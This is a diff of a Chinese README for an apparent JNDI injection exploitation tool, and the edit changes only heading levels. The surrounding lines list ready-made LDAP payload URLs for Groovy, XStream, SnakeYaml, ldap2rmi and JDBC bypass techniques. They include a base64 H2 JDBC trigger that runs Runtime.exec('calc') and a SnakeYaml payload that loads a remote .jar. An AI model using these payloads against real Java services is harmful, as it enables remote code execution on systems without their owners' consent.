@@ -30,7 +30,7 @@ tomcat-embed-core || tomcat-catalina <= 9.0.62 （Spring Boot Starter Tomcat <= 
 
 向 javaSerializedData 属性中写入 gadget 的序列化数据
 
-# Groovy
+## Groovy
 
 依赖:
 - groovy.lang.GroovyShell
@@ -39,11 +39,11 @@ tomcat-embed-core || tomcat-catalina <= 9.0.62 （Spring Boot Starter Tomcat <= 
 ldap://127.0.0.1:1389/groovy/command/calc
 ```
 
-# Websphere
+## Websphere
 
 通过 com.ibm.ws.client.applicationclient.ClientJ2CCFFactory 构造类加载。
 
-# jdbcBypass1
+## jdbcBypass1
 
 JDK版本 < 20
 
@@ -63,9 +63,9 @@ org.apache.tomcat.jdbc.pool.DataSourceFactory
 ldap://127.0.0.1:1389/jdbc1/org.h2.Driver/org.apache.tomcat.jdbc.pool.DataSourceFactory/base64/amRiYzpoMjptZW06dGVzdDtNT0RFPU1TU1FMU2VydmVyO2luaXQ9Q1JFQVRFIFRSSUdHRVIgdGVzdCBCRUZPUkUgU0VMRUNUIE9OIElORk9STUFUSU9OX1NDSEVNQS5UQUJMRVMgQVMgJy8vamF2YXNjcmlwdApqYXZhLmxhbmcuUnVudGltZS5nZXRSdW50aW1lKCkuZXhlYygiY2FsYyIpJw==
 ```
 
-# jdbcBypass2
+## jdbcBypass2
 
-# ldap2rmi
+## ldap2rmi
 
 通过设置 javaRemoteLocation 来使用 `com.sun.jndi.ldap.Obj#decodeRmiObject`*//85207 还原 Factory 对象，从ldap转换成rmi进行绕过
 
@@ -73,7 +73,7 @@ ldap://127.0.0.1:1389/jdbc1/org.h2.Driver/org.apache.tomcat.jdbc.pool.DataSource
 ldap://127.0.0.1:1389/ldap2rmi/rmi参数
 ```
 
-# SnakeYaml
+## SnakeYaml
 
 依赖：
 - org.yaml.snakeyaml.Yaml
@@ -82,7 +82,7 @@ ldap://127.0.0.1:1389/ldap2rmi/rmi参数
 ldap://127.0.0.1:1389/snakeyaml/url/base64/aHR0cDovLzEyNy4wLjAuMS8xLmphcg==
 ```
 
-# XStream
+## XStream
 
 依赖：
 - com.thoughtworks.xstream.XStream
@@ -91,7 +91,7 @@ ldap://127.0.0.1:1389/snakeyaml/url/base64/aHR0cDovLzEyNy4wLjAuMS8xLmphcg==
 ldap://127.0.0.1:1389/xstream/command/calc
 ```
 
-# MemoryXXE
+## MemoryXXE
 
 Tomcat中的 org.apache.catalina.users.MemoryUserDatabaseFactory
 
